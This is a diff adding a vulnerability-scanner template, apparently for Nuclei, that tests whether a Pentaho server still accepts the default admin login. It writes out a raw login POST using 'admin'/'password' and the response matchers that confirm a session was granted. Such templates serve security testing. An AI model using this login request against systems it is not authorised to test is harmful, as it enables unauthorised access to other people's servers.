@@ -1,0 +1,46 @@
+id: pentaho-default-login
+name: Pentaho Default Login
+author: pussycat0x
+severity: high
+description: Pentaho default admin credentials were discovered.
+tags:
+- pentaho
+- default-login
+- vuln
+- nuclei
+references:
+- https://www.hitachivantara.com/en-us/pdfd/training/pentaho-lesson-1-user-console-overview.pdf
+info:
+  cwe-id: CWE-522
+  cvss-score: 8.3
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:L/I:L/A:L
+  imported-from: nuclei
+requests:
+- raw:
+  - 'POST /pentaho/j_spring_security_check HTTP/1.1
+
+    Host: {{Host}}
+
+    Content-Type: application/x-www-form-urlencoded; charset=UTF-8
+
+
+    j_username={{user}}&j_password={{pass}}'
+  attack: pitchfork
+  payloads:
+    user:
+    - admin
+    pass:
+    - password
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    condition: and
+    part: header
+    words:
+    - pentaho/Home
+    - JSESSIONID=
+    case-insensitive: true
+  - type: status
+    status:
+    - 302
